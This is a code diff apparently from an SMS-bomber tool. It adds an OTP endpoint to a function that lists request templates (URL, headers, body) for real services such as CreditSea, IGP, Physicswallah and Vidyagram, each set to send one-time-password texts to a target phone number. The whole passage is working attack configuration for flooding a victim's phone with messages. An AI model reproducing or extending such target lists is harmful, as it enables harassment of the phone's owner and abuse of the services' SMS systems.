@@ -18,6 +18,7 @@ function targets(num) {
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
   return [
+    a("Backend","SMS","https://backend.creditsea.com/api/v1/otp/generate-otp","POST",{"accept":"application/json, text/plain, */*","accept-language":"en-US,en;q=0.9","content-type":"application/json","platform":"CREDITSEA"},J({"fName":null,"lName":null,"phoneNumber":n,"isWebUser":true})),
     a("Igp","SMS","https://www.igp.com/v2/loginSignup","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json; charset=UTF-8","x-requested-with":"XMLHttpRequest"},J({"email":"","mprefix":"91","mob":n,"cid":"99","claimNumber":false,"newUserFlag":false,"verifyOtp":false,"otp":"","isGuest":false,"isInternational":false})),
     a("Physicswallah","SMS","https://physicswallah.studybeepro.in/api/auth/login","POST",{"accept":"*/*","accept-language":"en-US,en;q=0.9","content-type":"application/json"},J({"phoneNumber":n,"smsType":"0","fallback":"false"})),
     a("Vidyagram","SMS",`https://vidyagram.studybeepro.site/auth.php?action=send_otp&mobile=${n}`,"GET",{"accept":"*/*","accept-language":"en-US,en;q=0.9"}),
